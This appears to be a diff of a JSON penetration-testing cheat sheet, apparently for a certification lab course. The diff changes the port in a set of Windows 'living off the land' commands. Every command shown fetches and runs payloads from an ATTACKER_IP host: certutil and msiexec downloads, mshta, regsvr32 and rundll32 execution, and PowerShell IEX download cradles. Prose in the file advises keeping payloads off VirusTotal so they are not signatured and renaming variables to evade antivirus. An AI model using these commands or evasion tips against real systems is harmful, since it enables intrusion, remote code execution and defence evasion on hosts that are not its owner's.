   "description": "Legitimate Windows binaries that can download files, execute code, or bypass restrictions. No need to upload tools — these are already on the target.",
   "commands": [
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP/payload.exe C:\\Windows\\Temp\\payload.exe",
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/payload.exe C:\\Windows\\Temp\\payload.exe",
     "explanation": "certutil as a downloader. Present on every Windows version, which is why it is the first thing to try"
    },
    {
-    "cmd": "mshta http://ATTACKER_IP/payload.hta",
+    "cmd": "mshta http://ATTACKER_IP:8081/payload.hta",
     "explanation": "mshta executing an HTA straight from a URL"
    }
   ],
@@ -25992,17 +25981,17 @@
   "interpretation": "The value of these is availability, not stealth: they are signed Microsoft binaries that already exist on the host, so nothing has to be installed and path-based restrictions often permit them. Claims that a given one bypasses AppLocker come from specific default rule sets and older builds, so verify on the host in front of you rather than assuming. Structurally they split in two: certutil and msiexec move a file, while mshta, regsvr32, rundll32 and InstallUtil execute content you must be hosting — and for the second group your Kali web server log is the fastest way to tell whether the target ever reached you. The split matters for triage. If your server shows no request, the problem is egress or the URL. If it shows the request but nothing reaches your listener, the payload ran and was stopped, or it ran and crashed, and the answer is a different payload rather than a different LOLBAS.\n\nTest any payload offline, against the product you actually saw on the box. Never upload it to VirusTotal: samples are shared with vendors, and a payload you submit can be signatured before you use it. On-disk packers and crypters are out of scope; the in-memory route - a PowerShell loader doing VirtualAlloc, a copy and CreateThread over msfvenom shellcode - is what the course teaches, and renaming the variables is often enough to beat the signature.",
   "alternatives": [
    {
-    "cmd": "regsvr32 /s /n /u /i:http://ATTACKER_IP/payload.sct scrobj.dll",
+    "cmd": "regsvr32 /s /n /u /i:http://ATTACKER_IP:8081/payload.sct scrobj.dll",
     "explanation": "regsvr32 fetching and running a remote scriptlet",
     "note": "The quoting and the trailing scrobj.dll are both required; it fails quietly if either is wrong."
    },
    {
-    "cmd": "rundll32.exe javascript:\"\\..\\mshtml,RunHTMLApplication\";document.write();h=new%20ActiveXObject(\"WScript.Shell\").Run(\"powershell -ep bypass -c IEX(iwr http://ATTACKER_IP/script.ps1)\")",
+    "cmd": "rundll32.exe javascript:\"\\..\\mshtml,RunHTMLApplication\";document.write();h=new%20ActiveXObject(\"WScript.Shell\").Run(\"powershell -ep bypass -c IEX(iwr http://ATTACKER_IP:8081/script.ps1)\")",
     "explanation": "rundll32 executing JavaScript that launches a PowerShell cradle",
     "note": "Long, heavily quoted and easily mangled in transit. Try it from a file rather than pasted through another layer."
    },
    {
-    "cmd": "msiexec /q /i http://ATTACKER_IP/evil.msi",
+    "cmd": "msiexec /q /i http://ATTACKER_IP:8081/evil.msi",
     "explanation": "msiexec installing an MSI from a URL, silently",
     "note": "Needs outbound HTTP from the target to your server, which a proxy or egress filter may not allow."
    },
@@ -26067,7 +26056,7 @@
     "note": "You have to supply the .csproj with the payload inside it, and MSBuild has to exist on the host."
    },
    {
-    "cmd": "powershell -version 2 -c 'IEX(New-Object Net.WebClient).DownloadString(\"http://ATTACKER_IP/script.ps1\")'",
+    "cmd": "powershell -version 2 -c 'IEX(New-Object Net.WebClient).DownloadString(\"http://ATTACKER_IP:8081/script.ps1\")'",
     "explanation": "PowerShell v2 downgrade, which predates constrained language mode",
     "note": "Requires the PowerShell 2 engine and .NET 2.0, both absent from modern patched Windows. Historical on current systems."
    },
@@ -26931,7 +26920,7 @@
     "explanation": "Linux root proof in one frame: flag, user, hostname, addresses"
    },
    {
-    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig",
+    "cmd": "cmd /c \"type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig\"",
     "explanation": "Windows administrator proof in one frame"
    }
   ],
